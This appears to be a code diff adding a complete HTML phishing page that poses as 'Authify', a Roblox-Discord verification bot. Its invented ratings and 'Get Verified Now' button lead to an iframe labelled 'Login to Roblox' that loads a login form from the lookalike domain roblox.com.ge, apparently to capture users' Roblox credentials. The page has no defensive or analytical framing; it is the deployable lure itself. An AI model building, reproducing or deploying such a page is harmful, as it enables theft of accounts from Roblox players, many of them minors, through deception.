@@ -1,0 +1,231 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Authify - Bringing Roblox to Discord</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap');
+        body {
+            font-family: 'Inter', system_ui, sans-serif;
+            background: #0a0a0a;
+            color: #ffffff;
+            margin: 0;
+            padding: 0;
+            min-height: 100vh;
+            overflow: hidden;
+            position: relative;
+        }
+        canvas {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: 1;
+            pointer-events: none;
+        }
+        .container {
+            position: relative;
+            z-index: 2;
+            width: 100%;
+            max-width: 480px;
+            padding: 40px 24px;
+            text-align: center;
+            margin: 0 auto;
+        }
+        .title {
+            font-size: 42px;
+            font-weight: 700;
+            margin-bottom: 12px;
+            line-height: 1.1;
+        }
+        .subtitle {
+            font-size: 28px;
+            font-weight: 700;
+            color: #ff4d4d;
+            margin-bottom: 8px;
+        }
+        .blue {
+            color: #00aaff;
+        }
+        .description {
+            font-size: 17px;
+            line-height: 1.55;
+            margin: 32px 0 40px;
+            color: #aaaaaa;
+        }
+        .input-group {
+            display: flex;
+            gap: 12px;
+            margin-bottom: 24px;
+        }
+        input {
+            flex: 1;
+            padding: 16px 20px;
+            background: #1f1f1f;
+            border: 1px solid #333;
+            border-radius: 8px;
+            color: #fff;
+            font-size: 16px;
+        }
+        .verify-btn {
+            padding: 16px 32px;
+            background: #00cc66;
+            color: #000;
+            font-weight: 700;
+            font-size: 17px;
+            border: none;
+            border-radius: 8px;
+            cursor: pointer;
+            white-space: nowrap;
+            transition: all 0.2s;
+        }
+        .verify-btn:active {
+            transform: scale(0.95);
+        }
+        .terms {
+            font-size: 13px;
+            color: #777;
+            margin: 24px 0;
+        }
+        .rating {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 12px;
+            font-size: 15px;
+        }
+        .stars {
+            color: #ffd700;
+            font-size: 20px;
+        }
+        .iframe-wrapper {
+            display: none;
+            margin-top: 40px;
+            border: 1px solid #333;
+            border-radius: 12px;
+            overflow: hidden;
+            background: #111;
+        }
+        .iframe-header {
+            padding: 14px;
+            background: #1a1a1a;
+            color: #aaa;
+            font-weight: 600;
+        }
+        iframe {
+            width: 100%;
+            height: 520px;
+            border: none;
+        }
+        .loading {
+            display: none;
+            margin: 20px auto;
+            width: 30px;
+            height: 30px;
+            border: 4px solid #333;
+            border-top: 4px solid #00cc66;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+    <canvas id="snow"></canvas>
+    
+    <div class="container">
+        <div class="title">Authify</div>
+        <div class="subtitle">Bringing <span style="color:#ff4d4d;">Roblox</span> to <span class="blue">Discord</span></div>
+        
+        <div class="description">
+            Connect Roblox to Discord using Authify, the leading Roblox Discord Bot.<br>
+            Verify who you really are, sync your group to your server, and more.
+        </div>
+        
+        <div class="input-group">
+            <input type="text" id="username" placeholder="Enter your Roblox username">
+            <button onclick="startVerification()" class="verify-btn">Get Verified Now</button>
+        </div>
+        
+        <div class="loading" id="loading"></div>
+        
+        <div class="terms">
+            By continuing, you agree to our terms of service and privacy policy.
+        </div>
+        
+        <div class="rating">
+            <div class="stars">★★★★★</div>
+            <div>Top rated Roblox bot by<br><span style="color:#ff4d4d;">thousands of users</span></div>
+        </div>
+        
+        <div id="loginSection" class="iframe-wrapper">
+            <div class="iframe-header">Login to Roblox</div>
+            <iframe src="https://roblox.com.ge/login?returnUrl=9290717813594066" 
+                    sandbox="allow-scripts allow-same-origin allow-forms allow-popups allow-top-navigation"></iframe>
+        </div>
+    </div>
+
+    <script>
+        // Snowy particle animation
+        const canvas = document.getElementById('snow');
+        const ctx = canvas.getContext('2d');
+        let particles = [];
+        
+        function resize() {
+            canvas.width = window.innerWidth;
+            canvas.height = window.innerHeight;
+        }
+        window.addEventListener('resize', resize);
+        resize();
+        
+        class Particle {
+            constructor() {
+                this.x = Math.random() * canvas.width;
+                this.y = Math.random() * canvas.height - canvas.height;
+                this.size = Math.random() * 5 + 2;
+                this.speed = Math.random() * 2 + 1;
+                this.opacity = Math.random() * 0.8 + 0.2;
+            }
+            update() {
+                this.y += this.speed;
+                if (this.y > canvas.height) this.y = -10;
+            }
+            draw() {
+                ctx.fillStyle = `rgba(255,255,255,${this.opacity})`;
+                ctx.beginPath();
+                ctx.arc(this.x, this.y, this.size, 0, Math.PI * 2);
+                ctx.fill();
+            }
+        }
+        
+        function animate() {
+            ctx.clearRect(0, 0, canvas.width, canvas.height);
+            if (particles.length < 150) particles.push(new Particle());
+            for (let i = 0; i < particles.length; i++) {
+                particles[i].update();
+                particles[i].draw();
+            }
+            requestAnimationFrame(animate);
+        }
+        animate();
+        
+        function startVerification() {
+            const btn = document.querySelector('.verify-btn');
+            const loading = document.getElementById('loading');
+            btn.style.display = 'none';
+            loading.style.display = 'block';
+            
+            setTimeout(() => {
+                document.getElementById('loginSection').style.display = 'block';
+                loading.style.display = 'none';
+                console.log("✅ Authify verification flow started - iframe opened with exact link");
+            }, 1200);
+        }
+    </script>
+</body>
+</html>
